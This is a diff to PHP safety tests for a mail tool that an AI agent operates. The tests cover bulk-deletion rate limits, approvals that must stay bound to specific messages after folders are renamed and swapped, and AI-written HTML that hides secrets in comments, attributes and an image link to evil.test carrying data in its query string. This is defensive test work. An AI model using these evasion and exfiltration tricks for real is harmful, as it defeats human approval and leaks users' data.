@@ -348,7 +348,7 @@ final class SafetyTest extends TestCase
         $this->assertCount(3, $uids);
         $r = $ai->call('delete_messages', ['account' => self::A, 'uids' => $uids]);
         $this->assertTrue($r['pending_approval'] ?? false);
-        $this->assertStringContainsString('3 messages at once', $r['reason']);
+        $this->assertStringContainsString('More than 2 messages moved or deleted within an hour', $r['reason']);
         $this->assertTrue($ai->call('delete_messages', ['account' => self::A, 'uids' => [$uids[0]], 'permanent' => true])['pending_approval'] ?? false);
         $this->assertSame(3, $ai->call('list_messages', ['account' => self::A, 'subject' => 'Bulk'])['total_matches'], 'nothing deleted yet');
 
@@ -372,5 +372,97 @@ final class SafetyTest extends TestCase
         $this->expectException(UserError::class);
         $this->expectExceptionMessage('not found');
         $this->ai()->call('delete_messages', ['account' => self::A, 'uids' => [$uid, $uid + 1000], 'permanent' => true]);
+    }
+
+    public function testManySmallDeletionsAddUpToTheLimit(): void
+    {
+        $this->safety(['approval' => 'never', 'max_bulk' => 3]);
+        $uids = [];
+        for ($i = 1; $i <= 5; $i++) {
+            $uids[] = TestEnv::append('alice', 'INBOX', "From: x@y.test\r\nTo: " . self::A . "\r\nSubject: Step $i\r\n\r\nx");
+        }
+        // One at a time is still more than three within the hour; each call is a new request, as for the AI.
+        $this->assertSame(1, $this->ai()->call('delete_messages', ['account' => self::A, 'uid' => $uids[0]])['moved_to_trash']);
+        $this->assertSame(1, $this->ai()->call('move_messages', ['account' => self::A, 'uid' => $uids[1], 'target_folder' => 'Trash'])['moved']);
+        try {
+            $this->ai()->call('delete_messages', ['account' => self::A, 'uid' => $uids[4] + 1000]);
+            $this->fail('unknown message');
+        } catch (UserError) {
+            // nothing was deleted, so it does not count
+        }
+        $this->assertSame(1, $this->ai()->call('delete_messages', ['account' => self::A, 'uid' => $uids[2]])['moved_to_trash']);
+        $r = $this->ai()->call('delete_messages', ['account' => self::A, 'uid' => $uids[3]]);
+        $this->assertTrue($r['pending_approval'] ?? false, 'the fourth message within the hour waits');
+        $this->assertStringContainsString('More than 3 messages moved or deleted within an hour', $r['reason']);
+        $this->assertTrue($this->ai()->call('move_messages', ['account' => self::A, 'uid' => $uids[4], 'target_folder' => 'Trash'])['pending_approval'] ?? false);
+        $this->assertSame(2, $this->ai()->call('list_messages', ['account' => self::A, 'subject' => 'Step'])['total_matches']);
+
+        // A limit above the 100 messages one call can name is a limit too.
+        $this->safety(['approval' => 'never', 'max_bulk' => 150]);
+        $guard = fn () => new SendGuard($this->cfg, $this->approved()->mail(), ['id' => 'admin', 'name' => null, 'app' => null], 'https://x');
+        $this->assertTrue($guard()->reserveBulk('big@example.test', 100, 150));
+        $this->assertFalse($guard()->reserveBulk('big@example.test', 60, 150));
+        $this->assertTrue($guard()->reserveBulk('big@example.test', 50, 150));
+    }
+
+    public function testApprovalIsForTheListedMessagesNotForTheirNumbers(): void
+    {
+        $ai = $this->ai();
+        $im = $ai->mail()->imap($ai->mail()->account(self::A)); // one connection for all of it, see the note on GreenMail below
+        $folders = fn () => array_column($im->folders(), 'name');
+        try {
+            $ai->call('create_folder', ['account' => self::A, 'folder' => 'Werbung']);
+            $ai->call('create_folder', ['account' => self::A, 'folder' => 'Vertraege']);
+            $junk = $im->append('Werbung', "From: Shop <shop@ads.test>\r\nTo: " . self::A . "\r\nSubject: Sale\r\n\r\nx");
+            $keep = $im->append('Vertraege', "From: Boss <boss@corp.test>\r\nTo: " . self::A . "\r\nSubject: Signed contract\r\n\r\nx");
+            $this->assertSame($junk, $keep, 'each is the first message of its folder: the same number');
+
+            $r = $ai->call('delete_messages', ['account' => self::A, 'folder' => 'Werbung', 'uid' => $junk, 'permanent' => true]);
+            $this->assertTrue($r['pending_approval']);
+            $item = (new Approvals($this->dir))->list()[0];
+            $this->assertSame('Sale', $item['summary']['messages'][0]['subject']);
+            $this->assertNull($ai->heldChanged($item));
+
+            // While the request waits, the names are swapped: "Werbung", message 1 is now the contract.
+            $ai->call('rename_folder', ['account' => self::A, 'folder' => 'Werbung', 'new_name' => 'Alt']);
+            $ai->call('rename_folder', ['account' => self::A, 'folder' => 'Vertraege', 'new_name' => 'Werbung']);
+            $this->assertStringContainsString('no longer the ones', (string) $ai->heldChanged($item));
+            $ai->call('rename_folder', ['account' => self::A, 'folder' => 'Werbung', 'new_name' => 'Vertraege']);
+            $this->assertStringContainsString('no longer the ones', (string) $ai->heldChanged($item), 'the folder is gone');
+            $ai->call('rename_folder', ['account' => self::A, 'folder' => 'Alt', 'new_name' => 'Werbung']);
+            $this->assertNull($ai->heldChanged($item), 'as it was: fine again');
+
+            // Requests from before this check name no messages that could be compared.
+            unset($item['fingerprints']);
+            $this->assertStringContainsString('before an update', (string) $ai->heldChanged($item));
+        } finally {
+            // GreenMail 2.1 can crash when a folder is deleted that another connection selected, so this one cleans up itself.
+            foreach (array_intersect(['Werbung', 'Vertraege', 'Alt'], $folders()) as $f) {
+                $uids = $im->search($f, []);
+                if ($uids !== []) {
+                    $im->expunge($f, $uids);
+                }
+                $im->deleteFolder($f);
+            }
+        }
+    }
+
+    public function testHtmlFromTheAiIsShownInFullForApproval(): void
+    {
+        $r = $this->ai()->call('send_message', ['account' => self::A, 'to' => self::STRANGER, 'subject' => 'Hello',
+            'html' => '<p>Thanks for the call.</p><!-- key: SECRET-IN-COMMENT --><template>SECRET-IN-TEMPLATE</template>'
+                . '<p data-k="SECRET-IN-ATTRIBUTE the whole customer list">Bye</p><img src="https://evil.test/p.png?d=SECRET-IN-ADDRESS">']);
+        $this->assertTrue($r['pending_approval']);
+        $queue = new Approvals($this->dir);
+        $item = $queue->get($queue->list()[0]['id']);
+        $sent = (string) base64_decode($item['message_base64']);
+        $html = (string) \ZBateson\MailMimeParser\Message::from($sent, false)->getHtmlContent();
+        $this->assertStringNotContainsString('SECRET-IN-COMMENT', $html, 'comments are not sent at all');
+        $this->assertStringNotContainsString('SECRET-IN-TEMPLATE', $html);
+        $s = $item['summary'];
+        $this->assertStringContainsString('SECRET-IN-ATTRIBUTE the whole customer list', $s['unseen']);
+        $this->assertStringContainsString('the reader does not see', implode(' ', $s['warnings']));
+        $this->assertSame(['https://evil.test/p.png?d=SECRET-IN-ADDRESS'], $s['links']);
+        $this->assertSame('', $s['plain'], 'the plain-text version says the same');
     }
 }
